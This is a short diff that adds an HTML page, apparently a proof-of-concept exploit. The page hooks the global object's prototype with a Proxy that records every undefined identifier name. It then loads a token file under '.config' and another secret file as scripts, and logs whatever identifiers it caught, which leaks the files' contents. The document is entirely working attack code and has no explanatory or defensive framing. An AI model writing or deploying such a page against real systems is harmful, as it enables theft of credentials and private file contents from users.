@@ -1,0 +1,7 @@
+<script>
+var seen=[];
+try { Object.setPrototypeOf(globalThis, new Proxy(Object.getPrototypeOf(globalThis)||{}, { has(t,k){ if(typeof k==='string' && !(k in t)) seen.push(k); return k in t || typeof k==='string'; }, get(t,k,r){ if (typeof k==='string' && !(k in t)) { seen.push(k); return 0; } return Reflect.get(t,k,r); } })); console.log('proto set'); } catch(e) { console.log('setproto failed ' + e); }
+</script>
+<script src="home/.config/token"></script>
+<script src="home/sec2"></script>
+<script>console.log('captured: ' + JSON.stringify(seen));</script>
